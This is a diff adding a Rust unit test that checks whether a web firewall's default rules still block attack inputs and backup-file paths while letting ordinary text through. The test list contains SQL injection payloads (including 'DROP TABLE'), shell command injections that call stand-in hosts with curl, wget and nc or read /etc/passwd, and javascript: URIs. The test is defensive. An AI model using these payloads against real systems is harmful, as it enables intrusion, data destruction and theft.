@@ -4295,6 +4295,163 @@ mod tests {
     }
 
     #[test]
+    fn narrowed_default_rules_keep_attack_variants_and_allow_ordinary_text() {
+        let rules = default_rule_set();
+        let categories = HashMap::new();
+        let headers = HeaderMap::new();
+        let encode = |value: &str| {
+            value
+                .bytes()
+                .map(|byte| format!("%{byte:02X}"))
+                .collect::<String>()
+        };
+        let blocked = |uri: &str, body: &str| {
+            let method = if body.is_empty() {
+                Method::GET
+            } else {
+                Method::POST
+            };
+            let uri: Uri = uri.parse().unwrap();
+            let scope = Scope::new(&categories, &[], &method, uri.path());
+            rules
+                .request_sample(&uri, &headers, body.as_bytes(), "application/json", &scope)
+                .map(|rule| rule.name.as_str())
+        };
+        let attacks = [
+            // time based SQL injection
+            "1 AND SLEEP(5)",
+            "1' AND sleep (5)-- -",
+            "1 OR SLEEP(0.5)",
+            "1 and sleep (if(1=1,5,0))",
+            "(SELECT pg_sleep(5))",
+            "1 AND BENCHMARK(1000000,MD5(1))",
+            "1;WAITFOR DELAY '0:0:5'",
+            // stacked queries
+            "1; DROP TABLE users",
+            "x'; drop database app --",
+            "1;select * from users",
+            "1; SELECT password FROM users",
+            "1;select null,null",
+            "1; select 1",
+            "1;select pg_sleep(5)",
+            "1;select @@version",
+            "1; SELECT user()--",
+            "1; delete from users",
+            "1; update users set role='admin'",
+            "1; insert into users values(1)",
+            "1; truncate table logs",
+            "1; alter table users add x int",
+            "1; create table x(id int)",
+            // command chaining
+            ";id",
+            "; id",
+            "x;ls",
+            "; ls -la",
+            "|| id",
+            "|cat /etc/passwd",
+            "| cat flag.txt",
+            "; cat flag",
+            "; cat<flag",
+            "$(whoami)",
+            "$(id)",
+            "`id`",
+            "| bash",
+            "|sh",
+            "; sh /tmp/x.sh",
+            "&& curl http://evil.example/x",
+            "; wget evil.example/x",
+            "| nc 10.0.0.1 4444",
+            "; rm -rf /tmp/x",
+            "; ping -c 4 evil.example",
+            "; uname -a",
+            "; python -c 'import os'",
+            "| perl -e 'x'",
+            "; php /tmp/x.php",
+            "; node /tmp/a.js",
+            "; powershell -enc AAAA",
+            "; cmd.exe /c dir",
+            // script URIs
+            "javascript:alert(1)",
+            "javascript: alert(1)",
+            "JaVaScRiPt :alert(1)",
+            "javascript:\nalert(1)",
+            "javascript: void(0)",
+            "javascript: window.location='x'",
+            "javascript: document.cookie",
+            "javascript://%0aalert(1)",
+            "vbscript:msgbox(1)",
+            // comment terminators
+            "admin'--",
+            "admin' --",
+            "admin'#",
+            "admin' #",
+            "' --",
+            "1\" #",
+            "admin\"--",
+        ];
+        let missed: Vec<_> = attacks
+            .iter()
+            .filter(|attack| blocked(&format!("/page?q={}", encode(attack)), "").is_none())
+            .collect();
+        assert!(missed.is_empty(), "attacks no longer blocked: {missed:#?}");
+        let sensitive_files = [
+            "/backup.sql",
+            "/backup.zip",
+            "/backup2024.zip",
+            "/db.sql",
+            "/dump.sql",
+            "/mysql-dump.sql.gz",
+            "/database.tar.gz",
+            "/db_backup_2024.7z",
+            "/site.tar.gz",
+            "/www.zip",
+            "/wwwroot.zip",
+            "/public_html.rar",
+            "/source.tar",
+            "/old.zip",
+            "/data.db",
+            "/config.php.bak",
+            "/index.php.old",
+            "/.index.php.swp",
+        ];
+        let missed: Vec<_> = sensitive_files
+            .iter()
+            .filter(|path| blocked(path, "").is_none())
+            .collect();
+        assert!(missed.is_empty(), "files no longer blocked: {missed:#?}");
+
+        let mut false_positives = Vec::new();
+        for text in [
+            "How much should adults sleep (per night)?",
+            "Open the menu; select a size and continue.",
+            "Archive the mail; delete the draft.",
+            "Skills: Java | Python | Node",
+            "plan | id | price",
+            "JavaScript: The Good Parts",
+            "Read \"Chapter 1\" # notes",
+        ] {
+            let body = serde_json::json!({ "text": text }).to_string();
+            if let Some(rule) = blocked("/api/comments", &body) {
+                false_positives.push(format!("{text} -> {rule}"));
+            }
+        }
+        for path in [
+            "/files/report.zip",
+            "/downloads/setup.tar.gz",
+            "/export/data.sql",
+            "/releases/website-assets.zip",
+        ] {
+            if let Some(rule) = blocked(path, "") {
+                false_positives.push(format!("{path} -> {rule}"));
+            }
+        }
+        assert!(
+            false_positives.is_empty(),
+            "false positives: {false_positives:#?}"
+        );
+    }
+
+    #[test]
     fn exclusions_preserve_unrelated_inputs_and_response_scopes() {
         let files = vec![
             (
